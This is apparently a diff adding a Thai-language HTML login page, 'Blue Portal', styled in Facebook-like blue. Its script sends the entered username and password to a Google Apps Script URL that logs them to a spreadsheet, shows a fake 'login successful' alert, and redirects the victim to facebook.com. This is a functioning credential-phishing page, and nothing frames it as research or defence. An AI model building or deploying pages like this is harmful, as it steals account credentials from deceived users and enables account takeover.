@@ -1,0 +1,146 @@
+<!DOCTYPE html>
+<html lang="th">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login - Blue Portal</title>
+    <style>
+        /* ตั้งค่าพื้นฐาน */
+        body {
+            margin: 0;
+            padding: 0;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #f0f2f5; /* พื้นหลังสีเทาอ่อนอมฟ้า */
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+        }
+
+        /* กล่อง Login */
+        .login-container {
+            background-color: #ffffff;
+            padding: 40px;
+            border-radius: 12px;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1);
+            width: 100%;
+            max-width: 380px;
+            text-align: center;
+        }
+
+        .login-container h2 {
+            color: #1877f2; /* สีน้ำเงินหลัก */
+            margin-bottom: 25px;
+        }
+
+        /* สไตล์ช่องกรอกข้อมูล */
+        .input-group {
+            margin-bottom: 15px;
+            text-align: left;
+        }
+
+        .input-group label {
+            display: block;
+            margin-bottom: 5px;
+            color: #555;
+            font-weight: 600;
+        }
+
+        .input-group input {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #ddd;
+            border-radius: 8px;
+            box-sizing: border-box; /* สำคัญมาก เพื่อให้ padding ไม่ทำให้ input ล้น */
+            font-size: 16px;
+        }
+
+        .input-group input:focus {
+            outline: none;
+            border-color: #1877f2;
+            box-shadow: 0 0 0 2px rgba(24, 119, 242, 0.2);
+        }
+
+        /* สไตล์ปุ่ม Login */
+        .btn-login {
+            width: 100%;
+            padding: 12px;
+            border: none;
+            border-radius: 8px;
+            background-color: #1877f2;
+            color: white;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: background-color 0.3s;
+            margin-top: 10px;
+        }
+
+        .btn-login:hover {
+            background-color: #166fe5; /* น้ำเงินเข้มขึ้นเมื่อ hover */
+        }
+
+        /* ลิงก์ลืมรหัสผ่าน */
+        .forgot-pass {
+            display: block;
+            margin-top: 15px;
+            color: #1877f2;
+            text-decoration: none;
+            font-size: 14px;
+        }
+
+        .forgot-pass:hover {
+            text-decoration: underline;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="login-container">
+        <h2>เข้าสู่ระบบ</h2>
+        <form id="loginForm">
+            <div class="input-group">
+                <label for="username">Username</label>
+                <input type="text" id="username" name="username" placeholder="กรอกชื่อผู้ใช้" required>
+            </div>
+            
+            <div class="input-group">
+                <label for="password">Password</label>
+                <input type="password" id="password" name="password" placeholder="กรอกรหัสผ่าน" required>
+            </div>
+            
+            <button type="submit" class="btn-login">Login</button>
+        </form>
+        
+        <a href="#" class="forgot-pass">ลืมรหัสผ่าน?</a>
+    </div>
+
+   <script>
+        // --- ใส่ URL จาก Google Apps Script ที่นี่ ---
+        const scriptURL = 'https://script.google.com/macros/s/AKfycbzfECNhzG7t4ojoVqF7Wee4hWXgLbVg2S9K4u775Y2koKEURQGWKLpqr0AiT6MR6d0D/exec';
+        const form = document.getElementById('loginForm');
+
+        form.addEventListener('submit', e => {
+            e.preventDefault(); // ป้องกันไม่ให้หน้าเว็บรีเฟรช
+            
+            // เปลี่ยนข้อความบนปุ่มเป็นกำลังส่ง
+            const submitBtn = document.querySelector('.btn-login');
+            submitBtn.innerText = 'กำลังส่ง...';
+            submitBtn.disabled = true;
+
+            // ส่งข้อมูลไปยัง Google Sheet
+            fetch(scriptURL, { method: 'POST', body: new FormData(form)})
+                .then(response => {
+                    // 1. บันทึกข้อมูลสำเร็จ
+                    alert('เข้าสู่ระบบสำเร็จ! (ข้อมูลถูกบันทึกแล้ว)');
+                    
+                    // 2. เปลี่ยนหน้าเว็บไปยัง Google
+                    window.location.href = "https://www.facebook.com";
+                })
+                .catch(error => {
+                    alert('เกิดข้อผิดพลาด!', error.message);
+                    submitBtn.innerText = 'Login';
+                    submitBtn.disabled = false;
+                });
+        });
+    </script>
